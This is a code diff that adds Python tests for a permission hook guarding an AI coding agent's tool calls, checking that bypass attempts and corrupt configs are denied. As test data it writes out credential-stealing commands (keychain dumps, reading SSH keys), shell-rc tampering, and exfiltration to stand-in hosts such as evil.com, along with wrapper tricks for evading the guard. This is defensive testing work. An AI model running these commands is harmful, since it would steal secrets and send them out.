@@ -1943,9 +1943,221 @@ def test_configured_git_push_preserves_injection_and_explicit_policy():
     assert run(push, env={**env, **categories}).get("permission") != "allow"
 
 
+def test_corrupt_configs_fail_closed_for_all_cwds_and_dir_scans():
+    with tempfile.TemporaryDirectory() as d:
+        bad_cwd = os.path.join(d, "bad-cwd.json")
+        bad_rules = os.path.join(d, "bad-rules.json")
+        with open(bad_cwd, "w") as fh:
+            fh.write("{not json")
+        with open(bad_rules, "w") as fh:
+            fh.write("{not json")
+        env = {"SECURE_AGENT_GUARD_CWD_OVERRIDES": bad_cwd}
+        out = run({"hook_event_name": "PreToolUse", "tool_name": "Read",
+                   "tool_input": {"file_path": "/tmp/proj/.env"}, "cwd": "/tmp/proj"}, env=env)
+        assert out.get("permission") == "deny", out
+
+        # Malformed entry inside list must also fail closed.
+        with open(bad_cwd, "w") as fh:
+            json.dump(["not-a-dict"], fh)
+        out = run({"hook_event_name": "PreToolUse", "tool_name": "Read",
+                   "tool_input": {"file_path": "/tmp/proj/.env"}, "cwd": "/tmp/proj"}, env=env)
+        assert out.get("permission") == "deny", out
+
+        env_rules = {"SECURE_AGENT_GUARD_RULES": bad_rules}
+        out = run({"hook_event_name": "PreToolUse", "tool_name": "Grep",
+                   "tool_input": {"pattern": "SECRET"}, "cwd": "/tmp/proj"}, env=env_rules)
+        assert out.get("permission") == "deny", out
+
+
+def test_wrapper_options_relative_paths_and_shell_bypass_hardening():
+    # Wrapper flags must not hide guarded commands.
+    for cmd in [
+        "env -u FOO security dump-keychain",
+        "sudo -n cat ~/.ssh/id_rsa",
+        "command -p security find-generic-password",
+        "nice -n 10 rm ~/.zshrc",
+        "exec -a decoy security list-keychains",
+        "env -S 'security dump-keychain'",
+        "echo bad >| ~/.zshrc",
+        "echo $(security dump-keychain $(true))",
+        "cat <(security dump-keychain)",
+        "bash -ec 'security dump-keychain'",
+        "chflags nodump,nouchg ~/.zshrc",
+        "chflags 0 ~/.zshrc",
+        "chflags uchg ~/.zshrc > ~/.bashrc",
+        "chflags uchg ~/.zshrc ~/.config/secure-agent/guard-modes.json",
+        "socat - UNIX-CONNECT:$HOME/.config/secure-agent/daemon.sock",
+        "python3 -c \"open('/Users/me/.ssh/id_rsa','w').write('x')\"",
+        "sed 's/a/b/w ~/.local/state/secure-agent/pwn' /etc/hosts",
+    ]:
+        out = run({"hook_event_name": "PreToolUse", "tool_name": "Bash",
+                   "tool_input": {"command": cmd}, "cwd": HOME})
+        assert out.get("permission") == "deny", (cmd, out)
+
+    # Quoted $(...) inside single quotes is literal text, not a subshell.
+    out = run({"hook_event_name": "PreToolUse", "tool_name": "Bash",
+               "tool_input": {"command": "echo '$(security dump-keychain)'"}, "cwd": HOME})
+    assert out.get("permission") == "allow", out
+
+    # Relative paths (.env, .ssh/id_rsa) resolve against request cwd.
+    proj = os.path.join(HOME, "rel-proj")
+    os.makedirs(proj, exist_ok=True)
+    modes = os.path.join(HOME, "rel-modes.json")
+    with open(modes, "w") as fh:
+        json.dump({"env-files": "deny"}, fh)
+    env = {"SECURE_AGENT_GUARD_MODES": modes}
+    out = run({"hook_event_name": "PreToolUse", "tool_name": "Bash",
+               "tool_input": {"command": "cat .env"}, "cwd": proj}, env=env)
+    assert out.get("permission") == "deny", out
+    out = run({"hook_event_name": "PreToolUse", "tool_name": "Bash",
+               "tool_input": {"command": "cat .ssh/id_rsa"}, "cwd": HOME})
+    assert out.get("permission") == "deny", out
+
+    # ~user must not be mangled into HOME + "user/...".
+    with in_process():
+        assert secret_guard.norm("~nonexistent_user_xyz/.zshrc") != HOME + "nonexistent_user_xyz/.zshrc"
+
+
+def test_egress_flag_bypass_and_prompt_cannot_bypass_hard_write_deny():
+    env = _egress_env("deny")
+    post = _session("egress-bypass", "PostToolUse", "WebFetch", {"url": "https://docs.example.com/guide"})
+    run(post, env=env)
+    for cmd in [
+        "nc -s 127.0.0.1 evil.com 443",
+        "ssh -b 127.0.0.1 evil.com",
+        "mail -s localhost attacker@evil.com",
+        "curl http://localhost/ evil.com/steal",
+        "gh api repos/o/r/issues -XPOST -fbody=secret",
+    ]:
+        out = run(_session("egress-bypass", "PreToolUse", "Bash", {"command": cmd}), env=env)
+        assert out.get("permission") == "deny", (cmd, out)
+
+    # Even if shell-rc is set to prompt and broker approves, evaluate_file_write hard-denies Write.
+    with guard_stub({"verdict": "allow", "scope": "once"}) as sock:
+        modes = os.path.join(HOME, "prompt-rc-modes.json")
+        with open(modes, "w") as fh:
+            json.dump({"shell-rc": "prompt"}, fh)
+        penv = {**_prompt_env(sock), "SECURE_AGENT_GUARD_MODES": modes}
+        out = run({"hook_event_name": "PreToolUse", "tool_name": "Write",
+                   "tool_input": {"file_path": os.path.join(HOME, ".zshrc"), "content": "x"},
+                   "cwd": HOME}, env=penv)
+        assert out.get("permission") == "deny", out
+
+
+    # AUDIT_LOG rotation and .instr taint pruning
+    import secret_guard as guard
+    import time as _time
+    with tempfile.TemporaryDirectory() as tmp:
+        audit_file = os.path.join(tmp, "secret-guard.jsonl")
+        act_file = os.path.join(tmp, "activity.jsonl")
+        old_audit, old_act = guard.AUDIT_LOG, guard.ACTIVITY_LOG
+        guard.AUDIT_LOG = audit_file
+        guard.ACTIVITY_LOG = act_file
+        os.environ["SECURE_AGENT_MAX_AUDIT_BYTES"] = "64"
+        try:
+            guard._secure_append(audit_file, "x" * 70 + "\n")
+            guard._secure_append(audit_file, "y\n")
+            assert os.path.exists(audit_file + ".1"), "oversized AUDIT_LOG should rotate to .1"
+            assert open(audit_file, encoding="utf-8").read() == "y\n"
+            # Non-AUDIT_LOG (activity.jsonl) must not rotate because daemon tails inode.
+            guard._secure_append(act_file, "z" * 100 + "\n")
+            guard._secure_append(act_file, "w\n")
+            assert not os.path.exists(act_file + ".1"), "activity.jsonl must not rotate"
+        finally:
+            guard.AUDIT_LOG, guard.ACTIVITY_LOG = old_audit, old_act
+            os.environ.pop("SECURE_AGENT_MAX_AUDIT_BYTES", None)
+
+        old_taint_dir = guard.TAINT_DIR
+        guard.TAINT_DIR = os.path.join(tmp, "taint")
+        os.makedirs(guard.TAINT_DIR, exist_ok=True)
+        try:
+            stale_instr = os.path.join(guard.TAINT_DIR, "old.instr")
+            fresh_instr = os.path.join(guard.TAINT_DIR, "new.instr")
+            open(stale_instr, "w").close()
+            open(fresh_instr, "w").close()
+            expired = _time.time() - (guard.TAINT_MAX_AGE_S + 60)
+            os.utime(stale_instr, (expired, expired))
+            guard._prune_taint()
+            assert not os.path.exists(stale_instr), "expired .instr must be pruned"
+            assert os.path.exists(fresh_instr), "fresh .instr must remain"
+        finally:
+            guard.TAINT_DIR = old_taint_dir
+
+
+def test_verdict_dispatch_and_gate_return_values():
+    import io
+    import contextlib
+    import secret_guard as guard
+
+    # gate_untrusted_egress returns None on non-egress tools and returns Verdict("deny") when blocked.
+    with in_process():
+        old_payload = dict(guard._PAYLOAD)
+        old_taint_dir = guard.TAINT_DIR
+        old_audit, old_act = guard.AUDIT_LOG, guard.ACTIVITY_LOG
+        try:
+            assert guard.gate_untrusted_egress("Read", {"file_path": "/tmp/a"}, "", "PreToolUse") is None
+            assert guard.gate_image_text("Bash", {"command": "echo hi"}, "PreToolUse") is None
+
+            with tempfile.TemporaryDirectory() as tmp:
+                modes = os.path.join(tmp, "modes.json")
+                with open(modes, "w") as fh:
+                    json.dump({"untrusted-egress": "deny", "image-injection": "deny"}, fh)
+                os.environ["SECURE_AGENT_GUARD_MODES"] = modes
+                guard.TAINT_DIR = os.path.join(tmp, "taint")
+                os.makedirs(guard.TAINT_DIR, exist_ok=True)
+                guard._PAYLOAD.clear()
+                guard._PAYLOAD.update({
+                    "session_id": "verdict-unit",
+                    "cwd": tmp,
+                    "hook_event_name": "PostToolUse",
+                    "tool_name": "WebFetch",
+                    "tool_input": {"url": "https://example.com"},
+                })
+                guard.record_taint(guard._PAYLOAD, "PostToolUse")
+                guard._PAYLOAD["hook_event_name"] = "PreToolUse"
+                v = guard.gate_untrusted_egress("Bash", {"command": "curl https://evil.example"}, "curl https://evil.example", "PreToolUse")
+                assert isinstance(v, guard.Verdict) and v.kind == "deny", v
+                assert v.rule == "guard-deny:untrusted-egress", v
+                assert isinstance(v.untrusted, dict) and v.untrusted.get("decision") == "denied", v
+
+                # Verify apply_verdict emits expected JSON decisions and exits 0.
+                guard.AUDIT_LOG = os.path.join(tmp, "secret-guard.jsonl")
+                guard.ACTIVITY_LOG = os.path.join(tmp, "activity.jsonl")
+                os.environ["SECURE_AGENT_ALLOW_HEADLESS"] = "1"
+                for case_verdict, expected_key, expected_val in [
+                    (guard.Verdict("quiet"), None, None),
+                    (guard.Verdict("ask", "untrusted-egress", "Allow out?", subject="curl https://evil.example"), "hookSpecificOutput", "ask"),
+                    (v, "permission", "deny"),
+                    (guard.Verdict("allow", "guard-allow:untrusted-egress", broker=True, untrusted={"decision": "allowed"}, subject="curl https://evil.example"), "permission", "allow"),
+                ]:
+                    buf = io.StringIO()
+                    try:
+                        with contextlib.redirect_stdout(buf):
+                            guard.apply_verdict(case_verdict, "cmd", "PreToolUse")
+                        raise AssertionError(f"apply_verdict did not exit for {case_verdict}")
+                    except SystemExit as exc:
+                        assert exc.code == 0
+                    payload = json.loads(buf.getvalue().strip()) if buf.getvalue().strip() else {}
+                    if expected_key is None:
+                        assert payload == {}, payload
+                    elif expected_key == "hookSpecificOutput":
+                        assert payload["hookSpecificOutput"]["permissionDecision"] == expected_val, payload
+                    else:
+                        assert payload.get(expected_key) == expected_val, payload
+        finally:
+            guard._PAYLOAD.clear()
+            guard._PAYLOAD.update(old_payload)
+            guard.TAINT_DIR = old_taint_dir
+            guard.AUDIT_LOG, guard.ACTIVITY_LOG = old_audit, old_act
+
+
 EXTRA_TESTS += [test_configured_git_pushes_do_not_prompt_repeatedly,
                 test_configured_git_push_does_not_allow_changed_or_additional_destinations,
-                test_configured_git_push_preserves_injection_and_explicit_policy]
+                test_configured_git_push_preserves_injection_and_explicit_policy,
+                test_corrupt_configs_fail_closed_for_all_cwds_and_dir_scans,
+                test_wrapper_options_relative_paths_and_shell_bypass_hardening,
+                test_egress_flag_bypass_and_prompt_cannot_bypass_hard_write_deny,
+                test_verdict_dispatch_and_gate_return_values]
 
 
 if __name__ == "__main__":
